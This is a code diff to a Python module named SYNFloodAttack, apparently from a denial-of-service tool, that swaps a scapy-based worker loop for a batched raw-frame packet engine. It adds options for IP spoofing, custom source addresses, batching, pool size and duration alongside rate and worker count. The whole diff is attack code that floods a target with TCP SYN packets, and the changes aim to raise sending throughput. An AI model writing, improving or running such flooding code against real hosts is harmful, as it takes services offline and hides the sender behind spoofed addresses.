@@ -1,60 +1,45 @@
-import asyncio
 from typing import Any
 
 import structlog
 
 from attack.base import BaseAttacker
-from core.rate_controller import GlobalRateController
-from utils.packet import PacketCrafter
+from engines.packet import make_job, resolve_ipv4, run_job
+from engines.packet.runner import split_target
 
 logger = structlog.get_logger(__name__)
 
 
 class SYNFloodAttack(BaseAttacker):
     name = "syn_flood"
-    description = "TCP SYN flood attack using raw sockets with optional IP spoofing"
+    description = "TCP SYN flood using pre-built raw frames and sendmmsg batches"
 
     async def run(
         self,
         target: str = "",
-        port: int = 443,
+        port: int = 0,
         rate: int = 1000,
         threads: int = 10,
         spoof: bool = False,
+        source_ip: str | None = None,
+        batch: int = 0,
+        pool_size: int = 16384,
         max_packets: int = 0,
+        max_requests: int = 0,
+        duration: float = 0.0,
         **kwargs: Any,
     ) -> None:
-        if not PacketCrafter.PACKET_AVAILABLE:
-            logger.error("scapy_required", message="SYN flood requires scapy. Install with: pip install scapy")
-            self.session.fail("scapy not available")
-            return
-
-        controller = GlobalRateController(rate)
-
-        async def worker() -> None:
-            while not self.session.is_stopped:
-                await self.session._pause_event.wait()
-                await controller.acquire()
-                if max_packets and self.session.stats.requests_attempted >= max_packets:
-                    self.session.stop()
-                    return
-                self.session.stats.requests_attempted += 1
-                sent = PacketCrafter.send_syn_flood(target, port, count=1, spoof=spoof)
-                if sent:
-                    self.session.stats.packets_sent += 1
-                    self.session.stats.packets_local_sent += 1
-                    self.session.stats.bytes_sent += 40
-                else:
-                    self.session.stats.errors += 1
-                if max_packets and self.session.stats.requests_attempted >= max_packets:
-                    self.session.stop()
-
-        tasks = [asyncio.create_task(worker()) for _ in range(threads)]
-        self.session._rate_samples = controller.samples
-
-        try:
-            await self.session.wait_for_stop()
-        finally:
-            for task in tasks:
-                task.cancel()
-            await asyncio.gather(*tasks, return_exceptions=True)
+        host, resolved_port = split_target(target, 443)
+        job = make_job(
+            vector="syn",
+            target_ip=resolve_ipv4(host),
+            port=port or resolved_port,
+            rate=rate,
+            workers=threads,
+            batch=batch,
+            spoof=spoof,
+            source_ip=source_ip,
+            pool_size=pool_size,
+            max_packets=max_packets or max_requests,
+            duration=duration,
+        )
+        await run_job(self.session, job)
